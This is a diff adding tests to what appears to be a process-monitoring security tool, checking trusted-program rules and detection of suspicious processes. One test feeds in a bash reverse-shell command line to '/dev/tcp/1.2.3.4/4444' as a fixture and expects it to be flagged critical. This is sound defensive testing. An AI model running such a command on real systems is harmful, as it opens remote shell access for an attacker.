@@ -378,3 +378,60 @@ def test_real_upgraded_process_detected_as_outdated(cfg, ctx, tmp_path):
     finally:
         proc.kill()
         _sh.rmtree(d, ignore_errors=True)
+
+
+# ---------------- trusted programs ----------------
+def _pm(cfg, ctx, trusted):
+    return ProcessMonitor({**cfg["monitors"]["process"], "trusted": trusted}, ctx)
+
+
+def test_trusted_rules_matching(cfg, ctx, tmp_path):
+    import getpass
+    me = getpass.getuser()
+    d = tmp_path / ".mount_NextclAB12" / "usr" / "bin"
+    d.mkdir(parents=True)
+    exe = d / "nextcloud"
+    exe.write_text("x")
+    exe.chmod(0o755)
+    glob_ = str(tmp_path) + "/.mount_Nextcl*/usr/bin/nextcloud"
+    info = {"exe": str(exe), "name": "AppRun", "username": me}
+    assert _pm(cfg, ctx, [glob_]).trusted_rule(info) == glob_
+    assert _pm(cfg, ctx, [{"exe": glob_, "user": me}]).trusted_rule(info)
+    assert not _pm(cfg, ctx, [{"exe": glob_, "user": "someone-else"}]).trusted_rule(info)
+    assert not _pm(cfg, ctx, [{"exe": glob_, "name": "other"}]).trusted_rule(info)
+    assert not _pm(cfg, ctx, [glob_.lower()]).trusted_rule(info)          # case-sensitive
+    exe.chmod(0o777)                                                       # tamperable -> not trusted
+    assert not _pm(cfg, ctx, [glob_]).trusted_rule(info)
+    bad = _pm(cfg, ctx, ["relative/path", 42, {"user": "x"}, glob_])     # bad rules skipped, good kept
+    assert [r["exe"] for r in bad.trusted] == [glob_]
+
+
+def test_trusted_skips_noise_but_not_reverse_shells(cfg, ctx):
+    pm = _pm(cfg, ctx, [])
+    base = {"name": "nc", "exe": "/tmp/app/nc", "cmdline": ["nc", "-l"]}
+    assert len(pm.analyze(base)) == 2                                     # tool name + temp dir
+    assert pm.analyze({**base, "trusted": True}) == []
+    shell = {**base, "cmdline": ["bash", "-i", ">&", "/dev/tcp/1.2.3.4/4444"], "trusted": True}
+    assert [f[0] for f in pm.analyze(shell)] == ["critical"]
+
+
+def test_trusted_live_process(cfg, ctx):
+    import getpass
+    import shutil as _sh
+    d = "/tmp/appimage_extracted_test1234/usr/bin"
+    os.makedirs(d, exist_ok=True)
+    exe = os.path.join(d, "coolwsd")
+    _sh.copy("/bin/sleep", exe)
+    os.chmod(exe, 0o755)
+    proc = subprocess.Popen([exe, "30"])
+    try:
+        time.sleep(0.3)
+        rule = {"exe": "/tmp/appimage_extracted_*/usr/bin/coolwsd", "user": getpass.getuser()}
+        hits = [a for a in _pm(cfg, ctx, [rule]).check() if a.indicators.get("pid") == proc.pid]
+        assert hits == []
+        hits = [a for a in _pm(cfg, ctx, []).check() if a.indicators.get("pid") == proc.pid]
+        assert [a.title for a in hits] == ["Process executing from temp/world-writable dir"]
+        assert hits[0].details["exe"] == exe                                # original case kept
+    finally:
+        proc.kill()
+        _sh.rmtree("/tmp/appimage_extracted_test1234", ignore_errors=True)
